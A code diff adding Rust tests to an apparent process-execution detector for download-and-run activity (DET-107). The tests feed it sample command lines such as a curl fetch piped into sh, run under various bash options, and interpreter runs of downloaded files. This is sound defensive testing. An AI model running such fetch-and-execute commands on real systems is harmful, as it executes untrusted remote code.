@@ -88,6 +88,10 @@ fn download_and_run() {
               "curl x | grep sh"] {
         assert!(one("/usr/bin/bash", &["bash", "-c", t]).is_empty(), "{}", t);
     }
+    // the text of -c, not the name of an option in front of it
+    for front in [&["-o", "pipefail", "-c"][..], &["-euo", "pipefail", "-c"], &["-ceo", "pipefail"], &["--rcfile", "/dev/null", "-c", "--"], &["-c", "-e"]] {
+        assert_eq!(one("/usr/bin/bash", &[&["bash"], front, &["curl -s http://x/a | sh"]].concat()), ["DET-107"], "{:?}", front);
+    }
     // a pipeline typed in a shell: two children of it, in either order
     for swap in [false, true] {
         let mut e = Execs::new();
@@ -102,6 +106,9 @@ fn download_and_run() {
     assert!(run(&mut e, 10.1, 13, 10, "/usr/bin/bash", "/usr/bin/bash", &["bash", "x.sh"]).is_empty()); // a script
     assert_eq!(dets(run(&mut e, 10.2, 14, 10, "/usr/bin/sudo", "/usr/bin/bash", &["sudo", "-u", "root", "bash", "-s"])), ["DET-107"]);
     assert!(run(&mut e, 12.0, 15, 10, "/usr/bin/bash", "/usr/bin/bash", &["bash"]).is_empty()); // too late
+    // no script, but the value of an option
+    run(&mut e, 20.0, 16, 10, "/usr/bin/curl", "/usr/bin/bash", &["curl", "http://x"]);
+    assert_eq!(dets(run(&mut e, 20.1, 17, 10, "/usr/bin/python3.14", "/usr/bin/bash", &["python3", "-W", "ignore"])), ["DET-107"]);
 }
 
 #[test]
@@ -114,6 +121,8 @@ fn downloaded_file() {
     assert_eq!(r[0].det, "DET-107");
     assert_eq!(Value::Object(r[0].objects[0].1.clone()), json!({"Type": "File", "Tool": "curl", "Path": "/tmp/w/a", "DownloadEvent": "1.0:9"}));
     assert_eq!(dets(run(&mut e, 60.0, 5, 4, "/usr/bin/bash", "/usr/bin/bash", &["sh", "-x", "a"])), ["DET-107"]);
+    assert_eq!(dets(run(&mut e, 60.0, 5, 4, "/usr/bin/python3.14", "/usr/bin/bash", &["python3", "-X", "/usr/bin/zgrep", "a"])), ["DET-107"]);
+    assert!(run(&mut e, 60.0, 5, 4, "/usr/bin/python3.14", "/usr/bin/bash", &["python3", "-X", "a", "/usr/bin/zgrep"]).is_empty());
     assert!(run(&mut e, 60.0, 5, 4, "/tmp/w/b", "/usr/bin/bash", &["./b"]).is_empty());
     assert!(run(&mut e, 9999.0, 5, 4, "/tmp/w/a", "/usr/bin/bash", &["./a"]).is_empty());
 }
@@ -267,6 +276,8 @@ fn installed_scripts_and_multi_call_programs() {
     let mut e = Execs::new();
     let mut what = |exe: &str, argv: &[&str]| run(&mut e, 1.0, 5, 4, exe, "/usr/bin/bash", argv).first().map(|f| f.objects[0].1["Command"].as_str().unwrap().to_string());
     assert_eq!(what("/usr/bin/python3.14", &["/usr/bin/python3", "-Es", "/usr/bin/lsb_release", "-a"]).as_deref(), Some("lsb_release"));
+    assert_eq!(what("/usr/bin/python3.14", &["python3", "-W", "ignore", "/usr/bin/lsb_release", "-a"]).as_deref(), Some("lsb_release"));
+    assert!(what("/usr/bin/python3.14", &["python3", "-X", "/usr/bin/lsb_release", "/tmp/x.py", "-a"]).is_none());
     assert_eq!(what("/usr/bin/kmod", &["lsmod"]).as_deref(), Some("lsmod"));
     assert_eq!(what("/usr/lib/cargo/bin/coreutils", &["uname", "-a"]).as_deref(), Some("uname"));
     assert!(what("/usr/bin/bash", &["bash", "/root/id"]).is_none() && what("/usr/bin/bash", &["bash", "-c", "id"]).is_none());
